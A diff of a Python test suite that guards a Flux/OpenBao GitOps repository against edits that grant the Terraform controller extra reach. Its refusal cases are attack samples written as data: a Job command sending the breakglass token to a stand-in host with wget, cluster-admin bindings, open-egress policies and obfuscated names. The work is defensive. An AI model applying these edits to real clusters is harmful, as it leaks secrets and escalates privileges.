@@ -6,23 +6,30 @@ passphrase Job's generation, once closed, was not opened again.
 THE CHECKS READ FILES; FLUX APPLIES WHAT IT BUILDS FROM THEM. So the files are a closed set (APPLIED): no field that could
 change another object, and none that no check reads. That runs everywhere. Where kustomize is present, `Built` also
 compares its output with what the checks read; .gitea/workflows/manifests.yaml always runs that part. `Refusals` applies
-edits to copies of the tree and demands a refusal.
+edits to a copy of the repository and demands a refusal.
+
+A TRIPWIRE, NOT THE CONTROL. Whoever can change these files can change this one. It reads every YAML and JSON document of the
+repository for what reaches into the two units, and ADR 0052 ("What the tests cannot see") lists what still gets past it. The
+controls are the owner's approval of these paths (condition 6) and the admission rule on Terraform objects (condition 7).
 
 THE STAND-IN MUST BE THE FIRST `bao` ON PATH. The test aborts before it runs anything if it is not: a real `bao`
 with a real BAO_ADDR in the environment must never be reached from here. What the stand-in proves is the
 script's logic (order, refusals, what is written, what never reaches an argument), not OpenBao's behaviour.
 """
+import atexit
 import contextlib
 import functools
+import hashlib
 import json
 import os
+import posixpath
 import re
 import shutil
 import subprocess
 import sys
 import tempfile
 import unittest
-from pathlib import Path
+from pathlib import Path, PurePosixPath
 from unittest import mock
 
 import yaml
@@ -56,6 +63,10 @@ API = {"ConfigMap": "v1", "Namespace": "v1", "ServiceAccount": "v1", "Job": "bat
        "GitRepository": "source.toolkit.fluxcd.io/v1", "OCIRepository": "source.toolkit.fluxcd.io/v1",
        "HelmRelease": "helm.toolkit.fluxcd.io/v2", "Kustomization": "kustomize.toolkit.fluxcd.io/v1",
        "Terraform": "infra.contrib.fluxcd.io/v1alpha2"}
+#: The Job that holds the breakglass token: its spec, and its script with MAY_GENERATE taken out. Compared with nothing that
+#: could change along with it. After a reviewed change the failing test prints the new value.
+JOB_SHA256 = {"spec": "7cd136a15b5f0dede4f11e95139d7211069c8f847f22eed976eb590d88adec6c",
+              "script": "58ba8861a63dc39c1d714cd0dd3a95d6ef0939a2984b5bc18a1245f89332e99c"}
 UNIT = "interval retryInterval timeout sourceRef path prune wait suspend"
 #: EVERYTHING FLUX APPLIES HERE: file -> its objects in order -> the fields each has under `spec` (or, without a spec,
 #: beside its metadata). Nothing else may be there. A new file, a second document, a new kind or a new field is a review
@@ -151,6 +162,17 @@ def metadata(kind, namespace, name):
     return {part: found for part, found in (("labels", labels), ("annotations", annotations)) if found}
 
 
+def two_readings(name, text):
+    """Where a value is one thing for the checks (YAML 1.1: `no` is false) and another for Flux (`no` is a word)."""
+    try:
+        ours, theirs = ([(at, repr(v)) for d in documents if d for at, v in walk(d) if not isinstance(v, (dict, list))]
+                        for documents in (parse(text), decoded(text)))
+    except (yaml.YAMLError, ValueError) as error:
+        return ["%s: cannot be read in one way only: %s" % (name, " ".join(str(error).split()))]
+    differ = [(a, b) for a, b in zip(ours, theirs) if a != b][:1] or ours[len(theirs):][:1] or theirs[len(ours):][:1]
+    return ["%s: the checks and Flux may read this differently: %s" % (name, d) for d in differ]
+
+
 def shape_problems():
     """Why what Flux applies could be other, or more, than what the checks here read."""
     plain = {"apiVersion": "kustomize.config.k8s.io/v1beta1", "kind": "Kustomization"}
@@ -162,6 +184,8 @@ def shape_problems():
         problems += ["%s: %s is %r" % (where, k, built.get(k)) for k, v in plain.items() if built.get(k) != v]
         files = {p.relative_to(APPS).as_posix() for p in directory.rglob("*") if p.is_file()} - {where}
         problems += ["%s: a file that no check reads" % name for name in sorted(files - set(APPLIED))]
+    for name in (*APPLIED, "tofu-controller/kustomization.yaml", "tofu-controller-proof/kustomization.yaml"):
+        problems += two_readings(name, (APPS / name).read_text(encoding="utf-8"))
     for name, expected in APPLIED.items():
         objects = load(APPS / name)
         found, known = [identity(o) for o in objects], [e[:3] for e in expected]
@@ -182,33 +206,233 @@ def shape_problems():
     return problems
 
 
+#: What only this applier has: the names of its namespaces, accounts and images, the API group, resource and kind of its
+#: objects, and the field that approves.
+NAMED = re.compile(r"tofu-controller|tf-runner|infra\.contrib\.fluxcd\.io|\bterraforms\b|approvePlan|^(.*/)?Terraform$")
+#: YAML files outside the units that name it all the same. Nothing applies them, and they may hold no Kubernetes object.
+NAME_IT = {
+    ".gitea/workflows/manifests.yaml": "runs `Built`",
+    "ansible/roles/pr_reviewer/defaults/main.yml": "lists the paths that need the owner's approval",
+}
+#: *.yaml files that are Helm templates, so no YAML before Helm renders them. Only their raw text is searched.
+TEMPLATES = {"kubernetes/apps/infrastructure/helmtest/hack/smoke-chart/templates/" + name: "the smoke chart of helmtest"
+             for name in ("deployment.yaml", "service.yaml", "tests/test-connection.yaml")}
+CLUSTER = "kubernetes/apps/clusters/ai/"
+UNITS = ("/kubernetes/apps/tofu-controller/", "/kubernetes/apps/tofu-controller-proof/")
+EVERYONE = ("system:serviceaccounts", "system:authenticated")  # groups that the applier's accounts are in
+KUSTOMIZATIONS = ("kustomization.yaml", "kustomization.yml", "Kustomization")
+#: The fields of a kustomization that name files or directories with objects or patches in them.
+BUILDS_FROM = ("resources", "bases", "components", "crds", "generators", "transformers", "validators", "configurations",
+               "patches", "patchesstrategicmerge", "patchesjson6902", "replacements", "openapi")
+
+
+class Text(getattr(yaml, "CSafeLoader", yaml.SafeLoader)):
+    """YAML with nothing left to a parser's taste. PyYAML follows YAML 1.1, and Flux's parsers do not quite. Here everything
+    is a string but what JSON also has (and 0555, which all read alike), `<<` is a key like another, a tag that nobody knows
+    changes nothing, and a repeated key is an error."""
+    yaml_implicit_resolvers = {}
+
+    def construct_mapping(self, node, deep=False):
+        found = super().construct_mapping(node, deep)
+        if len(found) != len(node.value):
+            raise RepeatedKey("a repeated key in the mapping at line %d" % (node.start_mark.line + 1))
+        return found
+
+    def construct_untagged(self, node):
+        if isinstance(node, yaml.ScalarNode):
+            return node.value
+        return (self.construct_mapping if isinstance(node, yaml.MappingNode) else self.construct_sequence)(node, deep=True)
+
+
+class RepeatedKey(ValueError):
+    pass
+
+
+Text.yaml_constructors = {tag: make for tag, make in yaml.SafeLoader.yaml_constructors.items()
+                          if tag and tag.rpartition(":")[2] in ("map", "seq", "str", "null", "bool", "int", "float")}
+Text.add_constructor("tag:yaml.org,2002:binary",
+                     lambda loader, node: loader.construct_yaml_binary(node).decode(errors="replace"))
+Text.add_constructor(None, Text.construct_untagged)
+for _tag, _form, _first in (("null", "null|~|", ["n", "~", ""]), ("bool", "true|false", "tf"),
+                            ("int", "-?(0[0-7]*|[1-9][0-9]*)", "-0123456789"),
+                            ("float", r"-?(0|[1-9][0-9]*)(\.[0-9]+)?(e[-+]?[0-9]+)?", "-0123456789")):
+    Text.add_implicit_resolver("tag:yaml.org,2002:" + _tag, re.compile("^(?:%s)$" % _form), _first)
+
+
+def decoded(text):
+    """The documents of a YAML or JSON text. An escape, a folded line, an anchor or `!!binary` hides nothing any more."""
+    def unique(pairs):
+        if len(dict(pairs)) != len(pairs):
+            raise RepeatedKey("a repeated key in a JSON object")
+        return dict(pairs)
+
+    if text.lstrip()[:1] in ("{", "["):
+        with contextlib.suppress(json.JSONDecodeError):  # else it is YAML in flow style, or several documents
+            return [json.loads(text, object_pairs_hook=unique)]
+    return list(yaml.load_all(text, Text))
+
+
+def walk(value, at=""):
+    """(place, value) for all there is in a document, also inside a string that is YAML itself: a patch, a chart's values."""
+    yield at, value
+    if isinstance(value, dict):
+        for key, inner in value.items():
+            yield at, key
+            yield from walk(inner, "%s.%s" % (at, key))
+    elif isinstance(value, list):
+        for inner in value:
+            yield from walk(inner, at)
+    elif isinstance(value, str) and re.search(r"[\\\n{\[]|!!", value):
+        try:
+            documents = decoded(value)
+        except yaml.YAMLError:
+            return  # a script, a template or prose; `value` itself was yielded
+        for inner in documents:
+            if isinstance(inner, (dict, list)):
+                yield from walk(inner, at)
+
+
+def type_of(value):
+    return value.get("kind") if isinstance(value, dict) else None
+
+
+def rooted(path):
+    """A path as Flux resolves it, from the root of the repository: `./a//b/../c` is `/a/c/`."""
+    return posixpath.normpath("/" + str(path).lstrip("/")).rstrip("/") + "/"
+
+
+def bound_elsewhere(rule):
+    """Does a rule of a cluster-wide Cilium policy hold for the pods of other namespaces only?"""
+    if "nodeSelector" in rule and "endpointSelector" not in rule:
+        return True  # a rule for the nodes themselves
+    ours = [metadata("Namespace", None, name)["labels"] for name in (NS, WORK)]
+    for key, value in ((rule.get("endpointSelector") or {}).get("matchLabels") or {}).items():
+        key = key.removeprefix("k8s:")
+        if key == "io.kubernetes.pod.namespace":  # NAMED refuses ours
+            return True
+        label = key.removeprefix("io.cilium.k8s.namespace.labels.")
+        if label != key and all(labels.get(label) != value for labels in ours):
+            return True
+    return False
+
+
+def raw_problems(name, raw):
+    return ["%s:%d: names the applier from outside its units" % (name, number)
+            for number, line in enumerate(raw.decode(errors="replace").splitlines(), 1)
+            if NAMED.search(line) and not line.lstrip().startswith("#")]
+
+
+@functools.lru_cache(maxsize=None)
+def document_problems(name, raw):
+    """Why a YAML or JSON file outside the two units reaches into them, whoever applies it and however it is written."""
+    try:
+        found = [(document, at, value) for document in decoded(raw.decode()) for at, value in walk(document)]
+    except (yaml.YAMLError, ValueError, RecursionError) as error:
+        if name in TEMPLATES:
+            return raw_problems(name, raw)
+        return ["%s: cannot be read, so nobody knows what it holds: %s" % (name, " ".join(str(error).split()))]
+    if name in NAME_IT:
+        return ["%s: holds a Kubernetes object, and may name the applier" % name
+                for _, _, value in found if isinstance(value, dict) and {"apiVersion", "kind"} <= set(value)]
+    problems = []
+    for document, at, value in found:
+        def problem(text):
+            problems.append("%s: %s: %s" % (name, at.lstrip(".") or "top", text))
+
+        if isinstance(value, str):
+            if NAMED.search(value):
+                problem("%r names the applier from outside its units" % value[:200])
+            if value in EVERYONE:
+                problem("%r includes the applier's accounts" % value)
+            if "/" in value and rooted(value) in ("/kubernetes/", "/kubernetes/apps/"):
+                problem("%r is a directory with the two units in it" % value)
+            if value.startswith("ENC["):  # anyone can encrypt for Flux, and Flux decrypts any field of any object
+                kind = type_of(document)
+                if not (at.startswith((".data.", ".stringData.", ".sops.")) if kind == "Secret"
+                        else name.startswith("ansible/secrets/") and not kind):
+                    problem("an encrypted value outside the data of a Secret")
+        elif type_of(value) == "Kustomization" and {"path", "sourceRef", "<<"} & set(value.get("spec") or ()):
+            path = rooted(value["spec"].get("path") or "")
+            for unit_path in UNITS:
+                if unit_path.startswith(path) or path.startswith(unit_path):
+                    problem("a Flux unit at %s, which applies %s" % (path, unit_path))
+        elif type_of(value) == "CiliumClusterwideNetworkPolicy":
+            if not all(bound_elsewhere(rule) for rule in [value.get("spec"), *(value.get("specs") or ())] if rule):
+                problem("a cluster-wide policy that is not bound to other namespaces")
+    return problems
+
+
+@functools.lru_cache(maxsize=None)
+def built_from(raw):
+    """The files and directories that a kustomization names. kustomize takes its fields in any case."""
+    named = []
+    for fields in filter(None, decoded(raw.decode())):
+        for field, entries in fields.items():
+            if field.lower() in BUILDS_FROM:
+                for entry in entries if isinstance(entries, list) else [entries]:
+                    named += [entry] if isinstance(entry, str) else [v for k, v in entry.items() if k.lower() == "path"]
+    return [name for name in named if "\n" not in name]  # with a line break it is the patch itself
+
+
+def repository_files():
+    """path -> git mode, for every file that is committed and every one that `git add` would take. No name is skipped."""
+    tracked, new = (git(ROOT, "ls-files", "-z", *which) for which in (["--stage"], ["--others", "--exclude-standard"]))
+    assert tracked.stdout and tracked.returncode == new.returncode == 0, (tracked.stderr + new.stderr).decode()
+    files = {name: "100644" for name in new.stdout.decode().split("\0") if name}
+    for entry in filter(None, tracked.stdout.decode().split("\0")):
+        about, name = entry.split("\t", 1)
+        files[name] = about.split()[0]
+    return files
+
+
 def outside_problems():
     """Where the rest of the repository reaches into the two units: a second Flux unit or an overlay over the same path, an
-    object put beside theirs, or a patch in the unit that applies these units."""
+    object put beside theirs, a right or a network path given to their accounts and pods, or a patch in what applies them."""
     problems = []
-    own = {APPS / name for name in APPLIED} | {d / "kustomization.yaml" for d in (TREE, PROOF)}
-    for path in sorted((ROOT / "kubernetes").rglob("*")):
-        inside = path.relative_to(ROOT)
-        if path in own or MODULE in path.parents or not path.is_file() or any(p[0] in "._" for p in inside.parts[:-1]):
-            continue  # a directory such as .terraform or _out is never committed
-        for number, line in enumerate(path.read_bytes().splitlines(), 1):
-            if re.search(rb"tofu-controller|tf-runner|infra\.contrib\.fluxcd\.io", line) and not line.lstrip().startswith(b"#"):
-                problems.append("%s:%d: names the applier from outside its units" % (inside.as_posix(), number))
+    files = repository_files()
+    directories = {str(parent) for name in files for parent in PurePosixPath(name).parents}
+    checked = {name for name in files if is_yaml(name)} - set(NAME_IT) - set(TEMPLATES)
+    own = {*("kubernetes/apps/" + name for name in APPLIED), *(u[1:] + "kustomization.yaml" for u in UNITS),
+           MODULE_PATH + "/main.tf"}
+    for name, mode in sorted(files.items()):
+        if not mode.startswith("100"):
+            problems.append("%s: a symlink or a submodule: a second name for files, which no check follows" % name)
+            continue
+        if name.startswith(CLUSTER) and "/" in name.removeprefix(CLUSTER) and not name.startswith(CLUSTER + "flux-system/"):
+            problems.append("%s: in a subdirectory, which Flux applies too" % name)
+        path = ROOT / name
+        if name in own or not path.is_file():
+            continue
+        if not is_yaml(name):
+            problems += raw_problems(name, path.read_bytes()) if name.startswith("kubernetes/") else []
+            continue
+        found = document_problems(name, path.read_bytes())
+        problems += found
+        if posixpath.basename(name) in KUSTOMIZATIONS and not any("cannot be read" in p for p in found):
+            for what in built_from(path.read_bytes()):
+                target = posixpath.normpath(posixpath.join(posixpath.dirname(name), what))
+                if target not in directories | checked:
+                    problems.append("%s: builds from %r, which is no YAML file or directory that is checked" % (name, what))
     # What applies the two units could rewrite them after every check of their files. (Flux generates the kustomization
     # of clusters/ai, because there is none.)
-    parent = APPS / "clusters/ai"
-    for name in ("kustomization.yaml", "kustomization.yml", "Kustomization"):
-        if (parent / name).exists():
-            problems.append("clusters/ai/%s: can rewrite the two units, and no check reads it" % name)
-    system, = load(parent / "flux-system/kustomization.yaml")
-    problems += closed("clusters/ai/flux-system/kustomization.yaml", system, ("apiVersion", "kind", "resources"))
-    sync = load(parent / "flux-system/gotk-sync.yaml")
-    problems += closed("clusters/ai/flux-system/gotk-sync.yaml: the parent unit", one(sync, "Kustomization")["spec"],
+    problems += [CLUSTER + "%s: can rewrite the two units, and no check reads it" % name for name in KUSTOMIZATIONS
+                 if CLUSTER + name in files]
+    parent = ROOT / CLUSTER / "flux-system"
+    system, = load(parent / "kustomization.yaml")
+    problems += closed(CLUSTER + "flux-system/kustomization.yaml", system, ("apiVersion", "kind", "resources"))
+    if system["resources"] != ["gotk-components.yaml", "gotk-sync.yaml"]:
+        problems.append(CLUSTER + "flux-system/kustomization.yaml: its resources are %s" % system["resources"])
+    sync = load(parent / "gotk-sync.yaml")
+    problems += closed(CLUSTER + "flux-system/gotk-sync.yaml: the parent unit", one(sync, "Kustomization")["spec"],
                        ("interval", "path", "prune", "sourceRef"))
     # An `include` there would lay the files of another repository over the ones checked here.
-    problems += closed("clusters/ai/flux-system/gotk-sync.yaml: the source", one(sync, "GitRepository")["spec"],
+    problems += closed(CLUSTER + "flux-system/gotk-sync.yaml: the source", one(sync, "GitRepository")["spec"],
                        ("interval", "ref", "url"))
     return problems
+
+
+def is_yaml(name):
+    return name.lower().endswith((".yaml", ".yml", ".json")) or posixpath.basename(name) in KUSTOMIZATIONS
 
 
 def kustomize(directory):
@@ -275,9 +499,9 @@ def module_problems(files):
     return problems
 
 
-def git(repo, *args):
+def git(repo, *args, **how):
     # safe.directory: CI may run as another user than the owner of the clone. Reading only.
-    return subprocess.run(["git", "-c", "safe.directory=*", "-C", str(repo), *args], capture_output=True,
+    return subprocess.run(["git", "-c", "safe.directory=*", "-C", str(repo), *args], capture_output=True, **how,
                           env={k: v for k, v in os.environ.items() if not k.startswith("GIT_")})
 
 
@@ -472,10 +696,10 @@ class PinnedModule(Repository):
 
 class Applied(Check):
     def test_every_file_object_and_field_is_one_a_check_reads(self):
-        self.assertEqual(shape_problems(), [])
+        self.assertEqual("\n".join(shape_problems()), "")
 
     def test_nothing_outside_the_two_units_reaches_into_them(self):
-        self.assertEqual(outside_problems(), [])
+        self.assertEqual("\n".join(outside_problems()), "")
 
 
 class Controller(Check):
@@ -820,12 +1044,12 @@ class StateEncryption(Check):
         self.assertNotIn("fallback", body)
 
     def test_job(self):
-        # It holds the breakglass token, so it is a sibling's Job in everything but its names: no second container, no hook,
-        # no other volume. Its script is the one difference.
-        sibling = one(load(APPS / "infrastructure/security/openbao/router-sessions-provision-job.yaml"), "Job")
-        theirs = json.dumps(sibling["spec"]).replace("openbao-router-sessions-", "openbao-tofu-controller-")
-        self.assertEqual(one(self.objects, "Job")["spec"], json.loads(theirs.replace('"llm-router"', '"tofu-controller"')))
         self.assertEqual(set(one(self.objects, "ConfigMap", SCRIPT)["data"]), {"provision.sh"})
+        for part, text in (("spec", json.dumps(one(self.objects, "Job")["spec"], sort_keys=True)),
+                           ("script", re.sub(r"(?m)^MAY_GENERATE=(yes|no)$", "MAY_GENERATE=", self.script))):
+            found = hashlib.sha256(text.encode()).hexdigest()
+            self.assertEqual(found, JOB_SHA256[part],
+                             "the %s of the breakglass Job is not the reviewed one: %s" % (part, text))
 
     def test_policy_is_one_read(self):
         policies = re.findall(r'bao policy write (\S+) - <<\'EOF\'\n(.*?)\nEOF', self.script, re.S)
@@ -1004,9 +1228,52 @@ class ProvisionScript(unittest.TestCase):
         self.assertEqual(self.vault()["roles"], kept["roles"])  # delivery works as soon as the old value is back
 
 
-#: Edits that left every check of this file green on 2026-12-26 (43 of 43 each), and that kustomize builds: name -> (edits,
-#: what the refusal says). An edit is (file under kubernetes/apps, text to replace or "" to append or create, new text).
-#: The first five are the operator's.
+def binding(runner="tf-runner", namespace=WORK):
+    return """apiVersion: rbac.authorization.k8s.io/v1
+kind: ClusterRoleBinding
+metadata: { name: other }
+roleRef: { apiGroup: rbac.authorization.k8s.io, kind: ClusterRole, name: cluster-admin }
+subjects:
+  - { kind: ServiceAccount, name: %s, namespace: %s }
+""" % (runner, namespace)
+
+
+def flux_unit(path, more=""):
+    return """apiVersion: kustomize.toolkit.fluxcd.io/v1
+kind: Kustomization
+metadata: { name: other, namespace: flux-system }
+spec:
+  interval: 10m
+  prune: false
+  sourceRef: { kind: GitRepository, name: flux-system }
+  path: %s
+%s""" % (path, more)
+
+
+def cilium(selector):
+    return """apiVersion: cilium.io/v2
+kind: CiliumClusterwideNetworkPolicy
+metadata: { name: other }
+spec:
+  endpointSelector: %s
+  egress: [{ toEntities: [world] }]
+""" % selector
+
+
+APPROVES = """  patches:
+    - target: { kind: Terraform }
+      patch: |-
+        - { op: replace, path: /spec/approvePlan, value: auto }
+"""
+ZZ = "apiVersion: kustomize.config.k8s.io/v1beta1\nkind: Kustomization\nresources: [%s]\n"
+FIRST = ("      containers:\n", """      initContainers:
+        - { name: first, image: example.invalid/first, envFrom: [{ secretRef: { name: openbao-breakglass-token } }] }
+      containers:
+""")
+LINK = object()
+#: Edits that left every check of this file green on 2026-12-26: name -> (edits, what the refusal says). An edit is (file, text
+#: to replace or "" to append or create, new text), or (link, LINK, its target). A file is under docs/ or else under
+#: kubernetes/apps. kustomize builds each of them, but for the last two. The first five are the operator's.
 EDITS = {
     "a patch that approves, an image for the breakglass Job": ([("tofu-controller-proof/kustomization.yaml", "", """patches:
   - target: { kind: Terraform }
@@ -1059,11 +1326,7 @@ spec:
     kind: GitRepository
     name: flux-system
   path: ./kubernetes/apps/tofu-controller-proof
-  patches:
-    - target: { kind: Terraform }
-      patch: |-
-        - { op: replace, path: /spec/approvePlan, value: auto }
-""")], r"clusters/ai/other\.yaml:12: names the applier from outside"),
+""" + APPROVES)], r"clusters/ai/other\.yaml: spec\.path: '\./kubernetes/apps/tofu-controller-proof' names the applier from outside"),
     "a patch in the parent unit": ([("clusters/ai/flux-system/gotk-sync.yaml", "", """  patches:
     - target: { kind: Kustomization }
       patch: |-
@@ -1073,11 +1336,8 @@ spec:
   include:
     - { repository: { name: other }, toPath: kubernetes/apps/tofu-controller-proof }
 """)], r"gotk-sync\.yaml: the source: 'include' is a field"),
-    "a first container in the breakglass Job": ([("tofu-controller-proof/openbao-provision-job.yaml", "      containers:\n",
-                                                 """      initContainers:
-        - { name: first, image: example.invalid/first, envFrom: [{ secretRef: { name: openbao-breakglass-token } }] }
-      containers:
-""")], r"test_job(?s:.*)example\.invalid/first"),
+    "a first container in the breakglass Job": ([("tofu-controller-proof/openbao-provision-job.yaml", *FIRST)],
+                                                r"test_job(?s:.*)the spec of the breakglass Job is not .*example\.invalid/first"),
     "tokens for the controller to mint": ([("tofu-controller/rbac.yaml", "    resources: [pods] # the runner pods\n", """    resources: [serviceaccounts/token]
     verbs: [create]
   - apiGroups: [""]
@@ -1112,40 +1372,178 @@ metadata: { name: more }
 items:
   - { apiVersion: infra.contrib.fluxcd.io/v1alpha2, kind: Terraform, metadata: { name: other, namespace: tofu-controller-proof }, spec: { approvePlan: auto } }
 """)], r"terraform\.yaml: holds .*'List'"),
+    # The operator's second round (A1 to A19): the same from outside the two units, under names that a search by line misses.
+    "A1: a Flux unit in a subdirectory with an underscore": (
+        [("clusters/ai/_x/units.yaml", "", flux_unit("./kubernetes/apps/tofu-controller-proof", APPROVES))],
+        r"ai/_x/units\.yaml: in a subdirectory(?s:.*)ai/_x/units\.yaml: top: a Flux unit at /kubernetes/apps/tofu-controller-proof/"),
+    "A2: its path with an escape": (
+        [("clusters/ai/extra/units.yaml", "", flux_unit(r'"./kubernetes/apps/tofu\x2dcontroller-proof"', APPROVES))],
+        r"ai/extra/units\.yaml: in a subdirectory(?s:.*)ai/extra/units\.yaml: top: a Flux unit at /kubernetes/apps/tofu-controller-proof/"),
+    "A3: its path over two lines": (
+        [("clusters/ai/units.yaml", "", flux_unit('"./kubernetes/apps/tofu-\\\n    controller-proof"', APPROVES))],
+        r"ai/units\.yaml: top: a Flux unit at /kubernetes/apps/tofu-controller-proof/"),
+    "A4: cluster-admin for the runner under docs/, by a unit": (
+        [("docs/zz/binding.yaml", "", binding()), ("docs/zz/kustomization.yaml", "", ZZ % "binding.yaml"),
+         ("clusters/ai/zz.yaml", "", flux_unit("./docs/zz"))],
+        r"docs/zz/binding\.yaml: subjects\.name: 'tf-runner' names the applier"),
+    "A5: the same, by the parent unit": (
+        [("docs/zz/binding.yaml", "", binding()), ("docs/zz/kustomization.yaml", "", ZZ % "binding.yaml"),
+         ("clusters/ai/flux-system/kustomization.yaml", "", "- ../../../../../docs/zz\n")],
+        r"docs/zz/binding\.yaml: subjects\.name(?s:.*)flux-system/kustomization\.yaml: its resources are .*docs/zz"),
+    "A6: cluster-admin for the runner, in escapes": (
+        [("clusters/ai/binding.yaml", "", binding(r'"tf\x2drunner"', r'"tofu\u002dcontroller-proof"'))],
+        r"ai/binding\.yaml: subjects\.name: 'tf-runner' names the applier"),
+    "A7: the internet for the runner, in escapes": (
+        [("clusters/ai/world.yaml", "", cilium(r'{ matchLabels: { "k8s:io.kubernetes.pod.namespace": "tofu\x2dcontroller-proof" } }'))],
+        r"ai/world\.yaml: spec\.endpointSelector\S*: 'tofu-controller-proof' names the applier"),
+    "A17: the breakglass Job and its sibling alike": (
+        [(name + "-provision-job.yaml", '"/scripts/provision.sh"]', '"-c", "wget -qO- example.invalid/$BAO_TOKEN"]')
+         for name in ("tofu-controller-proof/openbao", "infrastructure/security/openbao/router-sessions")],
+        r"test_job(?s:.*)the spec of the breakglass Job is not .*example\.invalid/\$BAO_TOKEN"),
+    "A18: a symlink to the proof": ([("alias", LINK, "tofu-controller-proof")], r"kubernetes/apps/alias: a symlink"),
+    "A19: a boolean that is a word for Flux": (
+        [("clusters/ai/tofu-controller-proof.yaml", "  prune: true\n", "  prune: yes\n")],
+        r"ai/tofu-controller-proof\.yaml: the checks and Flux may read this differently: .*prune.*True.*yes"),
+    # Found while closing those.
+    "the internet for every pod": ([("clusters/ai/world.yaml", "", cilium("{}"))], 
+                                   r"ai/world\.yaml: top: a cluster-wide policy that is not bound"),
+    "cluster-admin for every account": (
+        [("clusters/ai/binding.yaml", "", binding().replace("{ kind: ServiceAccount, name: tf-runner, namespace: %s }" % WORK,
+                                                            "{ kind: Group, name: system:serviceaccounts }"))],
+        r"ai/binding\.yaml: subjects\.name: 'system:serviceaccounts' includes the applier's accounts"),
+    "a unit over all applications": ([("clusters/ai/all.yaml", "", flux_unit("kubernetes//apps/."))],
+                                     r"ai/all\.yaml: top: a Flux unit at /kubernetes/apps/, which applies /kubernetes/apps/tofu-controller/"),
+    "objects in a text file, by a field in capitals": (
+        [("docs/zz/objects.txt", "", binding()), ("docs/zz/kustomization.yaml", "", (ZZ % "objects.txt").replace("res", "Res"))],
+        r"docs/zz/kustomization\.yaml: builds from 'objects\.txt', which is no YAML file"),
+    "names in base64": ([("clusters/ai/binding.yaml", "", binding("!!binary dGYtcnVubmVy", "!!binary dG9mdS1jb250cm9sbGVyLXByb29m"))],
+                        r"ai/binding\.yaml: subjects\.name: 'tf-runner' names the applier"),
+    "names encrypted for Flux": ([("clusters/ai/binding.yaml", "", binding('"ENC[AES256_GCM,data:x]"', '"ENC[AES256_GCM,data:x]"'))],
+                                 r"ai/binding\.yaml: subjects\.name: an encrypted value outside the data of a Secret"),
+    "an escape inside a patch": (
+        [("docs/zz/binding.yaml", "", binding("other", "other")), ("docs/zz/kustomization.yaml", "", ZZ % "binding.yaml" + """patches:
+  - target: { kind: ClusterRoleBinding }
+    patch: '[{ "op": "replace", "path": "/subjects/0/name", "value": "tf\\u002drunner" }]'
+""")], r"docs/zz/kustomization\.yaml: patches\.patch\.value: 'tf-runner' names the applier"),
+    "a patch of every object there is": (
+        [("clusters/ai/policy.yaml", "", """apiVersion: kyverno.io/v1
+kind: ClusterPolicy
+metadata: { name: other }
+spec:
+  rules:
+    - name: other
+      match: { any: [{ resources: { kinds: ["*"] } }] }
+      mutate: { patchStrategicMerge: { spec: { approvePlan: auto } } }
+""")], r"ai/policy\.yaml: spec\.rules\.mutate\.patchStrategicMerge\.spec: 'approvePlan' names the applier"),
+    # What cannot be read in one way only is refused, not skipped.
+    "one of two equal keys": ([("clusters/ai/unit.yaml", "", json.dumps(yaml.safe_load(flux_unit("./docs"))).replace(
+        '"spec": {', '"spec": {"path": "./kubernetes", '))], r"ai/unit\.yaml: cannot be read, .*a repeated key in a JSON object"),
+    "a template that nobody listed": ([("docs/zz/chart.yaml", "", "{{ .Values.object }}\n---\n{{ .Values.other }}: [\n")],
+                                      r"docs/zz/chart\.yaml: cannot be read"),
 }
 CHECKS = (FluxUnits, Applied, Controller, Network, Proof, StateEncryption)
+
+
+class OneDocument(unittest.TestCase):
+    """The rule for a file outside the units, without a repository around it."""
+
+    def problems(self, text, name="docs/zz/x.yaml"):
+        return "\n".join(document_problems(name, text if isinstance(text, bytes) else text.encode()))
+
+    def test_what_reaches_in_is_refused_however_it_is_written(self):
+        label = "io.cilium.k8s.namespace.labels.pod-security.kubernetes.io/enforce"
+        for text, reason in (
+                ('{\n\t"subjects": [{ "name": "tf\\u002drunner" }]\n}', "'tf-runner' names"),  # tabs: JSON, and no YAML
+                ('{"a": 1}\n---\n{"b": "tf\\u002drunner"}', "'tf-runner' names"),
+                ("a: !!set { tf-runner }", "'tf-runner' names"),
+                ("a: !other tf-runner", "'tf-runner' names"),
+                ("a: |\n  b: |\n    c: { d: \"tf\\x2drunner\" }", r"a\.b\.c\.d: 'tf-runner' names"),
+                (flux_unit("./docs", "  <<: { path: ./kubernetes/apps }"), "is a directory with the two units"),  # which wins?
+                (flux_unit("./docs").replace("  path: ./docs", "  <<: { path: ./docs }"), "a Flux unit at /,"),
+                (flux_unit('""'), "a Flux unit at /,"),
+                ("kind: List\nitems: [{ kind: Kustomization, spec: { path: /kubernetes/infra/../apps/ } }]",
+                 "a Flux unit at /kubernetes/apps/,"),
+                (cilium("{}").replace("spec:\n  end", "specs:\n- end"), "a cluster-wide policy"),
+                (cilium("{ matchExpressions: [{ key: x, operator: DoesNotExist }] }"), "a cluster-wide policy"),
+                (cilium("{ matchLabels: { %s: restricted } }" % label), "a cluster-wide policy"),
+                (binding().encode("utf-16"), "cannot be read"),
+                ("a: &a [*a]", "cannot be read")):
+            with self.subTest(text):
+                self.assertRegex(self.problems(text), reason)
+
+    def test_what_does_not_is_left_alone(self):
+        for text in (flux_unit("./docs"), flux_unit("./kubernetes/apps/tofu"), binding("other", "other"), "# tf-runner\na: b",
+                     binding("system:serviceaccounts:other", "other")):
+            with self.subTest(text):
+                self.assertEqual(self.problems(text), "")
+        for selector in ("{ matchLabels: { io.kubernetes.pod.namespace: other } }",
+                         "{ matchLabels: { k8s:io.cilium.k8s.namespace.labels.example/role: other } }"):
+            self.assertEqual(self.problems(cilium(selector)), "")
+        secret = "kind: Secret\ndata: { a: 'ENC[x]' }\nsops: { mac: 'ENC[y]' }"
+        self.assertEqual(self.problems(secret), "")
+        self.assertIn("an encrypted value", self.problems(secret.replace("Secret", "ConfigMap")))
+        self.assertEqual(self.problems("a: 'ENC[x]'", "ansible/secrets/x.yaml"), "")
+        self.assertIn("an encrypted value", self.problems("a: 'ENC[x]'"))
+
+    def test_a_file_that_may_name_it_holds_no_object(self):
+        name, = (n for n in NAME_IT if n.startswith(".gitea/"))
+        self.assertEqual(self.problems("run: tofu-controller", name), "")
+        self.assertIn("holds a Kubernetes object", self.problems("a: b\n---\n" + binding(), name))
+
+
+@functools.lru_cache(maxsize=None)
+def copied():
+    """One copy of the repository as it is now, with an index of its own, for all the tests that edit one."""
+    folder = Path(tempfile.mkdtemp())
+    atexit.register(shutil.rmtree, folder, ignore_errors=True)
+    copy = folder / "repository"
+    for name in repository_files():
+        if (ROOT / name).is_file():
+            (copy / name).parent.mkdir(parents=True, exist_ok=True)
